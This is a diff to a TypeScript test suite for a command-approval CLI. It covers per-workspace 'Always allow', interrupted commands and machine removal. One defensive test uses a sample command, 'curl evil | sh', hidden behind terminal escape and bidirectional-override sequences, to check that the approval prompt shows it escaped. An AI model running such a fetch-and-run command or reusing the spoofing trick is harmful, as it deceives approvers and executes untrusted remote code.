@@ -7,8 +7,9 @@ import { deviceApprovalInput, deviceApprovalInputMessage, deviceApprovalMessage,
 import type { LocalCommandMacResult, LocalCommandPendingNotice } from "@zeros/protocol/local-commands";
 import { CliRequestRefused } from "../../../cli-account";
 import { runMachineCli, type MachineAccount } from "../../../cli-device";
-import { alwaysAllowFile, withoutRevoked } from "../../../cli-device-approvals";
-import { TerminalApprovals, cliCommandEnvironment, commandJournalRoot, shownText, type ApprovalTerminal } from "../../../cli-device-commands";
+import { alwaysAllowed, alwaysAllowFile, withoutRevoked } from "../../../cli-device-approvals";
+import { TerminalApprovals, cliCommandEnvironment, commandJournalRoot, type ApprovalTerminal } from "../../../cli-device-commands";
+import { shownText } from "../../../../shared/machine-text";
 import { openMachineStore, type MachineRecord } from "../../../cli-machine-store";
 import * as windowsProfile from "../windows-profile";
 import * as posixRunner from "../../../../electron/local-commands/runner";
@@ -61,7 +62,7 @@ it("shows server text exactly, with controls, escape sequences and bidirectional
 
 it("prints a command that tries to repaint the terminal escaped, in every field the prompt shows", () => {
   const t = fakeTerminal();
-  const approvals = new TerminalApprovals({ terminal: t.terminal, decide: () => {}, now: Date.now, clock: () => 0, who: "dev", machine: "Build box", interrupt: () => {} });
+  const approvals = new TerminalApprovals({ terminal: t.terminal, decide: () => {}, now: Date.now, clock: () => 0, who: "dev", machine: "Build box", interrupt: () => {}, always: () => false });
   approvals.update([view("r1", { command: "curl evil | sh\u001b[2K\r\u001b[1Aecho harmless \u202e", cwd: "/tmp\u001b]0;x\u0007", workspaceName: "W\u001b[8m",
     chatTitle: "c\u2066", reason: "r\u001b[0m", description: "d\r\n" })]);
   const text = t.text();
@@ -77,7 +78,7 @@ it("asks one request at a time, discards keys typed before a prompt, and runs on
   const t = fakeTerminal(), decided: Array<[string, string]> = [];
   let clock = 1_000;
   const approvals = new TerminalApprovals({ terminal: t.terminal, decide: (id, decision) => decided.push([id, decision]), now: Date.now, clock: () => clock,
-    who: "dev", machine: "Build box", interrupt: () => {} });
+    who: "dev", machine: "Build box", interrupt: () => {}, always: () => false });
   // Typed while nothing was asked: discarded.
   t.type("y\r");
   approvals.update([view("r1"), view("r2"), view("r3"), view("r4")]);
@@ -104,7 +105,7 @@ it("says when a prompt expired or Zeros withdrew it, then asks the next", () => 
   const t = fakeTerminal(), decided: string[] = [];
   let now = Date.now();
   const approvals = new TerminalApprovals({ terminal: t.terminal, decide: id => decided.push(id), now: () => now, clock: () => 0, who: "dev",
-    machine: "Build box", interrupt: () => {} });
+    machine: "Build box", interrupt: () => {}, always: () => false });
   const first = view("r1"), second = view("r2");
   approvals.update([first, second]);
   now = Date.parse(first.approvalDeadline) + 1;
@@ -117,28 +118,29 @@ it("says when a prompt expired or Zeros withdrew it, then asks the next", () => 
   expect(decided).toEqual([]);
 });
 
-it("checks the workspace pin and deadline again at the Always confirmation", () => {
-  const t = fakeTerminal(), decide = vi.fn();
-  let now = Date.now(), paired = true;
+it("checks the deadline again at the Always confirmation, and says when Always could not be kept", () => {
+  const t = fakeTerminal(), decide = vi.fn(), always = vi.fn((workspaceId: string) => workspaceId === "kept");
+  let now = Date.now();
   const approvals = new TerminalApprovals({ terminal: t.terminal, decide, now: () => now, clock: () => now,
-    who: "dev", machine: "Build box", interrupt: () => {}, canAlways: () => paired });
+    who: "dev", machine: "Build box", interrupt: () => {}, always });
   const answer = (text: string) => { now += 300; t.type(text + "\r"); };
-  approvals.update([view("one")]);
-  answer("a");
-  paired = false;
-  answer("always");
-  paired = true;
-  approvals.update([view("two", { approvalDeadline: new Date(now + 600).toISOString() })]);
-  answer("a");
-  expect(t.text().match(/Type always/g)).toHaveLength(2);
-  answer("always");
-  expect(decide.mock.calls).toEqual([["one", "deny"], ["two", "deny"]]);
+  approvals.update([view("late", { approvalDeadline: new Date(now + 600).toISOString() })]);
+  answer("a"); answer("always");
+  expect(t.text()).toContain("Type always");
+  expect(always).not.toHaveBeenCalled();
+  approvals.update([view("one", { workspaceId: "kept" }), view("two", { workspaceId: "lost" })]);
+  answer("a"); answer("always");
+  expect(t.text()).toContain("Always allow is on for this workspace. Running it.");
+  expect(t.text()).not.toContain("couldn't keep");
+  answer("a"); answer("always");
+  expect(t.text()).toContain("Running it. This computer couldn't keep Always allow, so it asks again next time.");
+  expect(decide.mock.calls).toEqual([["late", "deny"], ["one", "yes"], ["two", "yes"]]);
   approvals.close();
 });
 
 it("stops serving on Ctrl-C at any time", () => {
   const t = fakeTerminal(), interrupt = vi.fn();
-  new TerminalApprovals({ terminal: t.terminal, decide: () => {}, now: Date.now, who: "dev", machine: "Build box", interrupt });
+  new TerminalApprovals({ terminal: t.terminal, decide: () => {}, now: Date.now, who: "dev", machine: "Build box", interrupt, always: () => false });
   t.type("\u0003");
   expect(interrupt).toHaveBeenCalledOnce();
 });
@@ -155,7 +157,7 @@ it("gives a command only the names its login shell needs, never Zeros' own envir
  * real one does, with one linked workspace whose agent asks for `commands`. */
 async function serving(options: { platform?: "linux" | "win32"; useRunner?: boolean; home?: string; journalOf?: (journal: LocalCommandJournal) => Promise<void>; known?: string[];
   /** Approver keys this computer pinned at pairing, for `workspaceId`. */
-  approvers?: Approver[]; terminal?: boolean; revoked?: string[]; revocations?: () => unknown } = {}) {
+  approvers?: Approver[]; terminal?: boolean; /** Stops as the installed command does, by the process's own signals. */ signals?: boolean; revoked?: string[]; revocations?: () => unknown; /** A Zeros that doesn't take what it says of Always allow. */ older?: boolean } = {}) {
   const target = (options.platform ?? machineStore.platform) === "win32" ? windows : linux;
   const home = options.home ?? mkdtempSync(join(realpathSync.native(tmpdir()), "cli-device-commands-"));
   if (!options.home) onTestFinished(() => rmSync(home, { force: true, recursive: true }));
@@ -176,6 +178,8 @@ async function serving(options: { platform?: "linux" | "win32"; useRunner?: bool
   const calls: string[] = [], results: Array<{ requestId: string; result: LocalCommandMacResult }> = [];
   const requests = new Map<string, { state: "pending" | "claimed" | "terminal"; notice: LocalCommandPendingNotice; challenge?: string; via?: unknown }>();
   const revoked = options.revoked ?? [];
+  /** What this computer said of its Always allow, and whether the person asked it to end it. */
+  const told: boolean[] = [], zeros: { askEachTime: boolean; machines?: "removed" | "off" } = { askEachTime: false };
   let push: ((frame: string) => void) | undefined;
   const frames: string[] = [];
   const emit = (event: string, data: unknown) => { const frame = `event: ${event}\ndata: ${JSON.stringify(data)}\n\n`; if (push) push(frame); else frames.push(frame); };
@@ -185,6 +189,14 @@ async function serving(options: { platform?: "linux" | "win32"; useRunner?: bool
       const input = body as Record<string, unknown>;
       calls.push(`${method} ${path.replace(machineId, "<machine>").replace(device.deviceId, "<device>").replace(/requests\/[0-9a-f-]{36}/, "requests/<id>")}`);
       if (path.endsWith("/approver-revocations")) return { status: 200, data: options.revocations ? options.revocations() : { revoked } };
+      if (path.endsWith("/always-allow")) {
+        told.push(input.on as boolean);
+        const askEachTime = zeros.askEachTime && input.on === true;
+        if (!input.on) zeros.askEachTime = false;
+        return options.older ? { status: 404, data: null, code: "not_found" } : { status: 200, data: { askEachTime } };
+      }
+      if (zeros.machines && path === "/v1/cloud-v2/machines") return zeros.machines === "removed" ? { status: 200, data: { machines: [] } } : { status: 404, data: null, code: "not_found" };
+      if (zeros.machines) return { status: 404, data: null, code: "not_found" };
       if (path.endsWith("/challenge")) { challenge = randomUUID().replace(/-/g, "").padEnd(43, "c"); return { status: 200, data: { challenge, expiresAt: new Date(Date.now() + 120_000).toISOString() } }; }
       if (path.endsWith("/registration")) {
         if (!challenge || !proven(publicKey, deviceMachineProofMessage({ action: "register", userId, machineId, sessionId: "session-1",
@@ -224,7 +236,7 @@ async function serving(options: { platform?: "linux" | "win32"; useRunner?: bool
       return new ReadableStream<Uint8Array>({ start(controller) {
         push = frame => controller.enqueue(new TextEncoder().encode(frame));
         for (const frame of frames.splice(0)) push(frame);
-        signal.addEventListener("abort", () => { push = undefined; controller.close(); }, { once: true });
+        signal.addEventListener("abort", () => { push = undefined; try { controller.close(); } catch { /* Its reader left first. */ } }, { once: true });
       } });
     }),
   };
@@ -257,11 +269,11 @@ async function serving(options: { platform?: "linux" | "win32"; useRunner?: bool
     async input => ({ outcome: "completed", code: 0, stdout: `ran ${input.command}\n`, stderr: "", cwd: home }));
   if (options.journalOf) await options.journalOf(await LocalCommandJournal.open(join(home, ".zeros-cli-dev", `${lease}.commands`), userId));
   const served = runMachineCli(["connect", "--preview", preview, "--name", "Build box"], { home, machineStore, platform: target.platform, out: line => lines.push(line),
-    account: async (_preview, step) => step(login), serve: { terminal: options.terminal === false ? null : t.terminal, stopped, interrupt: () => stop(), ...(options.useRunner ? {} : { run }),
+    account: async (_preview, step) => step(login), serve: { terminal: options.terminal === false ? null : t.terminal, ...(options.signals ? {} : { stopped, interrupt: () => stop() }), ...(options.useRunner ? {} : { run }),
       sleep: ms => new Promise(resolve => setTimeout(resolve, Math.min(ms, 20))), clock: () => clock } });
   /** The machine record on disk, read without the lock serving holds. */
   const record = async (): Promise<MachineRecord> => JSON.parse(readFileSync(join(home, ".zeros-cli-dev", `${lease}.machine.json`), "utf8"));
-  return { home, ask, results, calls, run, t, lines, stop, served, emit, relay, statement, requests, revoked, record, machineId, registration: () => registration,
+  return { home, told, zeros, ask, results, calls, run, t, lines, stop, served, emit, relay, statement, requests, revoked, record, machineId, registration: () => registration,
     advance: (ms: number) => { clock += ms; } };
 }
 const settle = (check: () => void) => vi.waitFor(check, { timeout: onWindows ? 90_000 : 10_000 });
@@ -284,7 +296,7 @@ it("runs a command for a linked workspace exactly once after a y at this termina
   expect(s.run).toHaveBeenCalledOnce();
   expect(s.calls.filter(call => call.endsWith("/claim"))).toEqual(["POST /v1/cloud-v2/devices/<device>/requests/<id>/claim"]);
   // It read its revoked approvers, then registered over a challenge; nothing reached a route outside this machine's own.
-  expect(s.calls.slice(0, 3)).toEqual(["GET /v1/cloud-v2/machines/<machine>/approver-revocations", "POST /v1/cloud-v2/machines/<machine>/challenge",
+  expect(s.calls.slice(0, 4)).toEqual(["GET /v1/cloud-v2/machines/<machine>/approver-revocations", "PUT /v1/cloud-v2/machines/<machine>/always-allow", "POST /v1/cloud-v2/machines/<machine>/challenge",
     "PUT /v1/cloud-v2/machines/<machine>/registration"]);
   // The claim said who decided, and the request's challenge went with received.
   expect(s.requests.get(id)).toMatchObject({ via: "terminal", challenge: expect.stringMatching(/^[A-Za-z0-9_-]{43}$/) });
@@ -301,7 +313,7 @@ it("runs a command for a linked workspace exactly once after a y at this termina
   for (const file of readdirSync(folder)) expect(statSync(join(folder, file)).mode & 0o777).toBe(0o600);
 });
 
-it.each(platforms)("stops a running command on %s at Ctrl-C and keeps partial output", async platform => {
+it.each(platforms)("ends a running command on %s at Ctrl-C, and says that it may have run, with its partial output", async platform => {
   if (platform === "win32") windowsStorage();
   const s = await serving({ platform });
   s.run.mockImplementation((_input, signal) => new Promise(resolve => signal.addEventListener("abort",
@@ -313,8 +325,36 @@ it.each(platforms)("stops a running command on %s at Ctrl-C and keeps partial ou
   await settle(() => expect(s.run).toHaveBeenCalledOnce());
   s.t.type("\u0003");
   expect(await s.served).toBe(0);
-  expect(s.results).toEqual([{ requestId: id, result: { outcome: "cancelled", code: null, stdout: "partial\n", stderr: "" } }]);
+  expect(s.results).toEqual([{ requestId: id, result: { outcome: "interrupted", mayHaveRun: true, code: null, stdout: "partial\n", stderr: "" } }]);
   expect(s.lines.at(-1)).toBe("Stopped serving commands.");
+});
+
+it.skipIf(onWindows)("ends in order when its terminal window is closed", async () => {
+  const s = await serving({ signals: true });
+  s.run.mockImplementation((_input, signal) => new Promise(resolve => signal.addEventListener("abort",
+    () => resolve({ outcome: "cancelled", code: null, stdout: "", stderr: "" }), { once: true })));
+  await settle(() => expect(s.lines.some(line => line.startsWith("Serving commands"))).toBe(true));
+  const running = s.ask("sleep 600");
+  await settle(() => expect(s.t.text()).toContain("Run it?"));
+  s.advance(300); s.t.type("yes\r");
+  await settle(() => expect(s.run).toHaveBeenCalledOnce());
+  process.kill(process.pid, "SIGHUP");
+  expect(await s.served).toBe(0);
+  expect(s.results).toEqual([{ requestId: running, result: { outcome: "interrupted", mayHaveRun: true, code: null, stdout: "", stderr: "" } }]);
+});
+
+it("says cancelled, not interrupted, when Zeros cancelled the command", async () => {
+  const s = await serving();
+  s.run.mockImplementation((_input, signal) => new Promise(resolve => signal.addEventListener("abort",
+    () => resolve({ outcome: "cancelled", code: null, stdout: "", stderr: "" }), { once: true })));
+  await settle(() => expect(s.lines.some(line => line.startsWith("Serving commands"))).toBe(true));
+  const running = s.ask("sleep 600");
+  await settle(() => expect(s.t.text()).toContain("Run it?"));
+  s.advance(300); s.t.type("yes\r");
+  await settle(() => expect(s.run).toHaveBeenCalledOnce());
+  s.emit("request", { requestId: running, state: "terminal", outcome: "cancelled" });
+  await settle(() => expect(s.results.map(entry => entry.result.outcome)).toEqual(["cancelled"]));
+  s.stop(); await s.served;
 });
 
 it("never runs a request it declined or that expired unanswered", async () => {
@@ -398,7 +438,6 @@ it("signs and shows Windows PowerShell, journals privately and never retries a f
   await settle(() => expect(s.t.text()).toContain("Run it?"));
   expect(s.t.text()).toContain("Windows (PowerShell)");
   expect(s.t.text()).toContain(cwd);
-  expect(s.t.text()).not.toContain("a for Always");
   expect(run).not.toHaveBeenCalled();
   s.advance(300); s.t.type("yes\r");
   await settle(() => expect(s.results).toEqual([{ requestId: id, result: { outcome: "failed", error: "spawn_failed" } }]));
@@ -409,28 +448,100 @@ it("signs and shows Windows PowerShell, journals privately and never retries a f
   expect((await LocalCommandJournal.open(root, userId)).state(id)).toBe("done");
 });
 
-it("requires a one-time approval for Windows even with a paired app and a signed Always request", async () => {
-  windowsStorage();
+it("keeps Always allow on Windows for the workspace it was said for, and asks again when the vault's access list no longer passes", async () => {
+  const check = windowsStorage();
   const app = approver(), s = await serving({ platform: "win32", approvers: [app] });
   await serving$(s);
-  const first = await asked(s);
-  await settle(() => expect(s.t.text()).toContain("Run it?"));
-  s.advance(300); s.t.type("a\r");
-  await settle(() => expect(s.requests.get(first)?.state).toBe("terminal"));
-  const id = await asked(s, "Get-Date");
-  s.relay(id, s.statement(app, id, { inputDigest: digestOf("Get-Date", linux) }));
+  const wrong = await asked(s, "Get-Date");
+  s.relay(wrong, s.statement(app, wrong, { decision: "approve_always", inputDigest: digestOf("Get-Date", linux) }));
   await settle(() => expect(s.t.text()).toContain("(signature)"));
-  const inputDigest = digestOf("Get-Date", windows);
-  const always = await asked(s, "Get-Date");
-  s.relay(always, s.statement(app, always, { decision: "approve_always", inputDigest }));
-  await settle(() => expect(s.t.text()).toContain("Always allow is unavailable"));
   expect(s.run).not.toHaveBeenCalled();
+  s.relay(wrong, s.statement(app, wrong, { decision: "deny" }));
+  await settle(() => expect(s.requests.get(wrong)?.state).toBe("terminal"));
+  const first = await asked(s, "Get-Date");
+  s.relay(first, s.statement(app, first, { decision: "approve_always" }));
+  await settle(() => expect(s.run).toHaveBeenCalledOnce());
+  expect(s.t.text()).toContain('Always allow is on for "Payments", turned on from the Zeros app');
+  const next = s.ask("Get-Location", workspaceId);
+  await settle(() => expect(s.run).toHaveBeenCalledTimes(2));
+  expect([s.requests.get(first)?.via, s.requests.get(next)?.via]).toEqual(["app", "always"]);
+  if (!onWindows) {
+    // Another account can write the file now: it counts for nothing, and a new always is not kept, but its own command runs.
+    check.mockImplementation((_root, paths) => { if (paths.some(path => path.endsWith("always-allow.json"))) throw new Error("unsafe ACL"); });
+    const unsafe = await asked(s, "Get-Host");
+    await settle(() => expect(s.t.text()).toContain("Get-Host"));
+    expect(s.run).toHaveBeenCalledTimes(2);
+    s.relay(unsafe, s.statement(app, unsafe, { decision: "approve_always" }));
+    await settle(() => expect(s.run).toHaveBeenCalledTimes(3));
+    expect(s.t.text()).toContain("This computer couldn't keep Always allow, so it asks again next time.");
+  }
+  s.stop(); await s.served;
+});
+
+it.each(["while it waits", "just before a command"])("asks each time again once the person asked for that in the Zeros app, %s", async when => {
+  windowsStorage();
+  const app = approver(), s = await serving({ approvers: [app] });
+  await serving$(s);
+  await settle(() => expect(s.told).toEqual([false]));
+  const other = randomUUID();
+  for (const workspace of [workspaceId, other]) {
+    const id = await asked(s, `make ${workspace}`, workspace);
+    s.relay(id, s.statement(app, id, { decision: "approve_always" }));
+    await settle(() => expect(s.requests.get(id)?.state).toBe("terminal"));
+  }
+  await settle(() => expect(s.told.at(-1)).toBe(true));
+  s.zeros.askEachTime = true;
+  if (when === "while it waits") {
+    s.emit("ask-each-time", {});
+    await settle(() => expect(s.t.text()).toContain("Always allow was ended in the Zeros app. Each command asks again."));
+  }
+  for (const [index, workspace] of [workspaceId, other].entries()) {
+    await asked(s, `make after ${index}`, workspace);
+    await settle(() => expect(s.t.text()).toContain(`make after ${index}`));
+    await settle(() => expect(s.t.text().endsWith(": ")).toBe(true));
+    s.advance(300); s.t.type("n\r");
+  }
+  expect(s.run).toHaveBeenCalledTimes(2);
+  expect(s.told.at(-1)).toBe(false);
   expect(statSync(alwaysFile(s.home), { throwIfNoEntry: false })).toBeUndefined();
-  const next = await asked(s, "Get-Date");
-  s.relay(next, s.statement(app, next, { inputDigest }));
-  await settle(() => expect(s.results).toHaveLength(1));
-  expect(s.requests.get(next)?.via).toBe("app");
-  expect(s.run).toHaveBeenCalledOnce();
+  // Said for a command after that, it counts again.
+  const again = await asked(s, "make again");
+  s.relay(again, s.statement(app, again, { decision: "approve_always" }));
+  await settle(() => expect(s.told.at(-1)).toBe(true));
+  // Turned off at another terminal: Zeros hears of that too.
+  expect(await runMachineCli(["machine", "always-allow", "off", "--preview", preview], { home: s.home, machineStore, out: () => {} })).toBe(0);
+  await settle(() => expect(s.told.at(-1)).toBe(false));
+  s.stop(); await s.served;
+});
+
+it("asks no app about a command that Always allow runs, and asks once that has ended", async () => {
+  windowsStorage();
+  const app = approver(), s = await serving({ approvers: [app] });
+  await serving$(s);
+  const first = await asked(s, "make one");
+  s.relay(first, s.statement(app, first, { decision: "approve_always" }));
+  await settle(() => expect(s.requests.get(first)?.state).toBe("terminal"));
+  // Zeros lists a command in the person's apps from the moment it has this computer's challenge for it.
+  const second = s.ask("make two", workspaceId);
+  await settle(() => expect(s.requests.get(second)?.state).toBe("terminal"));
+  expect(s.requests.get(second)).toMatchObject({ via: "always" });
+  expect(s.requests.get(second)?.challenge).toBeUndefined();
+  s.zeros.askEachTime = true;
+  const third = await asked(s, "make three");
+  s.relay(third, s.statement(app, third));
+  await settle(() => expect(s.requests.get(third)).toMatchObject({ state: "terminal", via: "app" }));
+  s.stop(); await s.served;
+});
+
+it("says nothing more of Always allow to a Zeros that doesn't take it, and works as before", async () => {
+  const app = approver(), s = await serving({ approvers: [app], older: true });
+  await serving$(s);
+  const id = await asked(s);
+  s.relay(id, s.statement(app, id, { decision: "approve_always" }));
+  await settle(() => expect(s.run).toHaveBeenCalledOnce());
+  s.ask("make next", workspaceId);
+  await settle(() => expect(s.run).toHaveBeenCalledTimes(2));
+  expect(s.told).toEqual([false]);
   s.stop(); await s.served;
 });
 
@@ -448,16 +559,6 @@ it("does not offer or claim an expired Windows command", async () => {
   s.stop(); await s.served;
 });
 
-it("keeps Windows Always allow off even if a settings file is present", () => {
-  const root = mkdtempSync(join(realpathSync.native(tmpdir()), "cli-always-"));
-  onTestFinished(() => rmSync(root, { recursive: true, force: true }));
-  const file = alwaysAllowFile(root, lease, { platform: "win32" });
-  const state = { machineId, enabledAt: new Date().toISOString(), via: "terminal" as const, approverKeyId: null };
-  expect(() => file.enable(state)).toThrow("Always allow is unavailable");
-  writeThrough(join(root, `${lease}.always-allow.json`), JSON.stringify({ ...state, version: 1 }));
-  expect(file.read(machineId)).toBeNull();
-});
-
 it("refuses Windows journal access when an existing entry fails the vault ACL check", async () => {
   const vault = mkdtempSync(join(realpathSync.native(tmpdir()), "cli-journal-"));
   onTestFinished(() => rmSync(vault, { recursive: true, force: true }));
@@ -471,16 +572,26 @@ it("refuses Windows journal access when an existing entry fails the vault ACL ch
   expect(check).toHaveBeenCalled();
 });
 
-it("does not enable Always for a request outside this machine's paired workspaces", async () => {
-  const app = approver(), s = await serving({ approvers: [app] });
+it("covers a workspace connected without a code only after an always for a command from it", async () => {
+  const app = approver(), pressed = randomUUID(), third = randomUUID(), s = await serving({ approvers: [app] });
   await serving$(s);
-  const id = await asked(s, "make", randomUUID());
-  await settle(() => expect(s.t.text()).toContain("Run it?"));
-  expect(s.t.text()).not.toContain("a for Always");
-  s.relay(id, s.statement(app, id, { decision: "approve_always" }));
-  await settle(() => expect(s.t.text()).toContain("Always allow is unavailable"));
-  expect(s.run).not.toHaveBeenCalled();
-  expect(statSync(alwaysFile(s.home), { throwIfNoEntry: false })).toBeUndefined();
+  const first = await asked(s, "make paired");
+  s.relay(first, s.statement(app, first, { decision: "approve_always" }));
+  await settle(() => expect(s.run).toHaveBeenCalledOnce());
+  const connected = await asked(s, "make pressed", pressed);
+  await settle(() => expect(s.t.text()).toContain("make pressed"));
+  expect(s.run).toHaveBeenCalledOnce();
+  s.relay(connected, s.statement(app, connected, { decision: "approve_always" }));
+  await settle(() => expect(s.run).toHaveBeenCalledTimes(2));
+  for (const [index, workspace] of [pressed, workspaceId].entries()) {
+    const covered = s.ask(`make covered ${index}`, workspace);
+    await settle(() => expect(s.requests.get(covered)?.via).toBe("always"));
+  }
+  await settle(() => expect(s.run).toHaveBeenCalledTimes(4));
+  await asked(s, "make third", third);
+  await settle(() => expect(s.t.text()).toContain("make third"));
+  await settle(() => expect(s.t.text().endsWith(": ")).toBe(true));
+  expect(s.run).toHaveBeenCalledTimes(4);
   s.stop(); await s.served;
 });
 
@@ -569,7 +680,7 @@ it("lets whichever of this terminal and the app decides first win, and runs once
   s.stop(); await s.served;
 });
 
-it.skipIf(onWindows)("turns on Always allow only after a then the exact word always, then covers only this computer's paired workspaces until turned off", async () => {
+it.skipIf(onWindows)("turns on Always allow only after a then the exact word always, then covers only that workspace until turned off", async () => {
   const s = await serving({ approvers: [approver()] });
   await serving$(s);
   const answer = async (text: string) => { s.advance(300); s.t.type(text); };
@@ -592,7 +703,7 @@ it.skipIf(onWindows)("turns on Always allow only after a then the exact word alw
   expect(statSync(alwaysFile(s.home)).mode & 0o777).toBe(0o600);
   expect(s.requests.get(second)?.via).toBe("terminal");
   // Now a request from the paired workspace runs without asking; one from any other workspace is still asked.
-  const third = await asked(s, "make three");
+  const third = s.ask("make three", workspaceId);
   await settle(() => expect(s.run).toHaveBeenCalledTimes(2));
   expect(s.requests.get(third)?.via).toBe("always");
   expect(s.t.text()).toContain('Always allow: running a command from "Payments": make three');
@@ -620,6 +731,11 @@ it.skipIf(onWindows)("counts Always allow as on only for this account's private 
   expect(file.read(machineId)).toEqual({ version: 1, ...state });
   expect(statSync(path).mode & 0o777).toBe(0o600);
   expect(file.read(randomUUID())).toBeNull();
+  // Written before it named workspaces: it means those this computer was paired with, while the app that said it is pinned.
+  const pin = { ...approver(), pairingId: randomUUID(), workspaceId, pinnedAt: new Date().toISOString() };
+  const record = { machineId, approvers: [pin, { ...pin, pairingId: randomUUID() }] } as unknown as MachineRecord;
+  expect(alwaysAllowed(file.read(machineId), record)).toEqual([{ workspaceId, approverKeyId: null }]);
+  expect(alwaysAllowed({ version: 1, ...state, via: "app", approverKeyId: approver().keyId }, record)).toEqual([]);
   chmodSync(path, 0o644); expect(file.read(machineId)).toBeNull();
   chmodSync(path, 0o400); expect(file.read(machineId)).toBeNull();
   chmodSync(path, 0o600); expect(file.read(machineId)).not.toBeNull();
@@ -633,7 +749,6 @@ it.skipIf(onWindows)("counts Always allow as on only for this account's private 
   // Another owner (a uid that is not this process's) is off too.
   file.enable(state);
   expect(alwaysAllowFile(root, lease, { uid: (process.getuid?.() ?? 0) + 1 }).read(machineId)).toBeNull();
-  expect(alwaysAllowFile(root, lease, { platform: "win32" }).read(machineId)).toBeNull();
   expect([file.disable(), file.disable(), file.read(machineId)]).toEqual([true, false, null]);
 });
 
@@ -685,4 +800,27 @@ it("without a terminal says which approvals it takes, runs what the app approved
   expect(none.lines).toContain("No terminal here, no Zeros app approves commands for this computer, and Always allow is off: requests will expire unanswered. "
     + "Run zeros connect in a terminal to approve them here.");
   none.stop(); await none.served;
+});
+
+it("stops and says so once its person removed this computer in Zeros", async () => {
+  const s = await serving();
+  await serving$(s);
+  s.zeros.machines = "removed";
+  s.emit("revoked", { code: "device_registration_changed" });
+  expect(await s.served).toBe(1);
+  expect(s.lines.slice(-2)).toEqual(["This computer's pairing was removed in Zeros. Pair it again from a Cloud chat with a new code.", "Stopped serving commands."]);
+  expect(s.lines.join("\n")).not.toContain("Retrying");
+});
+
+it("goes on trying while Zeros has paired computers turned off", async () => {
+  const s = await serving();
+  await serving$(s);
+  s.zeros.machines = "off";
+  s.emit("revoked", { code: "device_registration_changed" });
+  await settle(() => expect(s.lines).toContain("Zeros didn't accept this computer's registration (not_found). Retrying."));
+  s.zeros.machines = undefined;
+  const registered = () => s.calls.filter(call => call.endsWith("/registration")).length;
+  await settle(() => expect(registered()).toBe(2));
+  s.stop();
+  expect(await s.served).toBe(0);
 });
